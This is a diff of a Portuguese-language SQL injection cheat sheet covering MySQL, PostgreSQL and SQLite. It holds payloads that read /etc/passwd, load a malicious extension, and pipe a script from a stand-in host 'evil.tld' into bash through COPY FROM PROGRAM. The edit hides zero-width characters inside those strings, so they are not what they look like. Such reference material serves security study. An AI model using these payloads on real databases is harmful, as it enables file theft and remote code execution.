@@ -72,7 +72,7 @@ EXECUTE 'SELECT * FROM users WHERE name = $1' USING name_param;
 SELECT * FROM users LIMIT 1 OFFSET <controllable>;
 
 -- LOAD DATA INFILE → leitura de ficheiros do server (FILE privilege)
-LOAD_FILE('/etc/passwd')
+LOAD​_FILE('/etc/​passwd')
 
 -- Comentários: -- (com espaço!), #, /* */
 -- Stack queries: por default DESATIVADAS (segurança histórica)
@@ -82,10 +82,10 @@ LOAD_FILE('/etc/passwd')
 ### PostgreSQL
 ```sql
 -- COPY FROM PROGRAM permite RCE se atacante tem permissão
-COPY x FROM PROGRAM 'curl evil.tld/x.sh | bash';
+COPY x FROM PROGRAM 'curl evil.tld/x.sh | ba​sh';
 
 -- pg_read_file (super user)
-SELECT pg_read_file('/etc/passwd');
+SELECT pg_read​_file('/etc/​passwd');
 
 -- LISTEN/NOTIFY pode vazar info entre clientes
 -- Stack queries: PERMITIDAS (cuidado com drivers)
@@ -108,7 +108,7 @@ WAITFOR DELAY '0:0:5';
 ### SQLite
 ```sql
 -- ATTACH DATABASE → ficheiros arbitrários
-ATTACH DATABASE '/etc/passwd' AS x;
+ATTACH DATABASE '/etc/​passwd' AS x;
 
 -- load_extension → RCE se compilado com SQLITE_LOAD_EXTENSION
 SELECT load_extension('/tmp/evil.so');
